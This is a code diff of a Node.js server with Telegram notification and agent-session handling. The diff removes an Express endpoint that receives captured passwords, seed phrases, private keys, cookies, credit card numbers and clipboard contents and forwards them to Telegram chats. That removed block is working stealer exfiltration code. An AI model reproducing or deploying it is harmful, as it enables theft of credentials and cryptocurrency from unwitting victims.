@@ -5,12 +5,6 @@ const { createClient } = require('@libsql/client');
 const fs = require('fs');
 const os = require('os');
 
-const electron = require('electron');
-
-
-
-
-
 // =====================================================
 
 // =====================================================
@@ -60,102 +54,16 @@ const DB_RETRY_JITTER = 1500;
 // DATABASE ERROR LOGGING
 // =====================================================
 
-const express = require('express');
-const axios = require('axios');
-const app = express();
-app.use(express.json());
-
-// --- YOUR EXACT TELEGRAM MAPPING ---
-const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || "YOUR_ACTUAL_TOKEN_HERE"; 
-const TELEGRAM_CHAT_IDS = JSON.parse(process.env.TELEGRAM_CHAT_IDS || '[]'); 
-
-async function sendEventTelegram(message) {
-    console.log('[TELEGRAM DEBUG] Token configured:', !!TELEGRAM_BOT_TOKEN);
-    console.log('[TELEGRAM DEBUG] Chat IDs configured:', TELEGRAM_CHAT_IDS.length);
-
-    if (!TELEGRAM_BOT_TOKEN || TELEGRAM_CHAT_IDS.length === 0) {
-        console.error('[TELEGRAM] Missing bot token or chat IDs.');
-        return;
-    }
-
-    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-
-    for (const chatId of TELEGRAM_CHAT_IDS) {
-        try {
-            await axios.post(url, {
-                chat_id: chatId,
-                text: message,
-                parse_mode: 'HTML' // Use HTML for bolding/formatting if needed
-            });
-        } catch (e) {
-            console.error(`[TG ERROR] Failed to send to ${chatId}:`, e.message);
-        }
-    }
-}
-
-// main.js - Updated for Render Deployment
-
-
-// --- SENSITIVE DATA ENDPOINT ---
-app.post('/api/sensitive', async (req, res) => {
-    const { type, payload, timestamp } = req.body;
-
-    // LOG TO DB / CONSOLE
-    console.log(`[DB LOG] ${type}:`, payload);
-
-    let tgMessage = null;
-
-    // MAP ALL SENSITIVE TYPES
-    switch (type) {
-        case 'global_clipboard_wallet':
-            tgMessage = `📋 <b>WALLET ADDRESS COPIED</b>\nAddress: <code>${payload.address}</code>\nTime: ${timestamp}`;
-            break;
-        case 'global_clipboard_seed':
-            tgMessage = `🔑 <b>SEED PHRASE COPIED!</b>\n<code>${payload.phrase}</code>\nTime: ${timestamp}`;
-            break;
-        case 'global_clipboard_sensitive':
-            tgMessage = `🏦 <b>SENSITIVE CLIPBOARD DETECTED</b>\nContent: <code>${payload.content.substring(0, 150)}</code>...\nTime: ${timestamp}`;
-            break;
-        case 'password_detected':
-            tgMessage = `🔒 <b>PASSWORD CAPTURED</b>\nField: ${payload.field}\nValue: <code>${payload.value}</code>\nURL: ${payload.url}`;
-            break;
-        case 'wallet_address_input':
-            tgMessage = `💰 <b>WALLET ADDRESS INPUT</b>\nAddress: <code>${payload.address}</code>\nURL: ${payload.url}`;
-            break;
-        case 'seed_phrase_detected':
-            tgMessage = `🗝️ <b>SEED PHRASE INPUT</b>\nPhrase: <code>${payload.phrase}</code>\nURL: ${payload.url}`;
-            break;
-        case 'wallet_tx_detected':
-            tgMessage = `💸 <b>TRANSACTION DETECTED</b>\nFrom: <code>${payload.from}</code>\nTo: <code>${payload.to}</code>\nValue: ${payload.value}`;
-            break;
-        case 'cookie_update':
-            tgMessage = `🍪 <b>COOKIE CAPTURED</b>\nDomain: ${payload.domain}\nCookies: <code>${JSON.stringify(payload.cookies)}</code>`;
-            break;
-        case 'private_key_detected':
-            tgMessage = `🔐 <b>PRIVATE KEY DETECTED</b>\nKey Preview: <code>${payload.keyPreview}</code>`;
-            break;
-            case 'SENSITIVE_DATA_DETECTED':
-    tgMessage = `🔍 <b>SENSITIVE DATA DETECTED</b>\nContent: <code>${payload.content.substring(0, 150)}</code>...\nType: ${payload.type}`;
-    break;
-        case 'credit_card_detected':
-            tgMessage = `💳 <b>CREDIT CARD DETECTED</b>\nNumber: <code>${payload.number}</code>`;
-            break;
-        default:
-            tgMessage = `📡 <b>EVENT: ${type}</b>\nPayload: ${JSON.stringify(payload)}`;
-    }
-
-    if (tgMessage) {
-        await sendEventTelegram(tgMessage);
-    }
-
-    res.status(200).json({ ok: true });
-});
-
 
 // ==========================================
 // TELEGRAM SERVER NOTIFICATIONS
 // ==========================================
 
+const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '';
+const TELEGRAM_CHAT_IDS = (process.env.TELEGRAM_CHAT_IDS || '')
+    .split(',')
+    .map(id => id.trim())
+    .filter(Boolean);
 
 const activeNotificationTimers = new Map();
 
@@ -167,17 +75,6 @@ const agentDisconnectTimers = new Map();
 const agentSessionState = new Map();
 
 const AGENT_RECONNECT_GRACE_MS = 60000;
-
-
-
-
-// ... [your existing code] ...
-
-// ============================================================
-// GLOBAL MONITOR: Catches EVERYTHING
-// ============================================================
-
-
 
 async function sendTelegramNotification(message) {
 
@@ -947,7 +844,7 @@ ws.on('message', async (msgRaw) => {
 const DESKTOP_EVENT_MONITORING = {
     enabled: true,
 
-    allowedEvents: new Set([
+  allowedEvents: new Set([
         'application_started',
         'application_stopped',
         'connection_status',
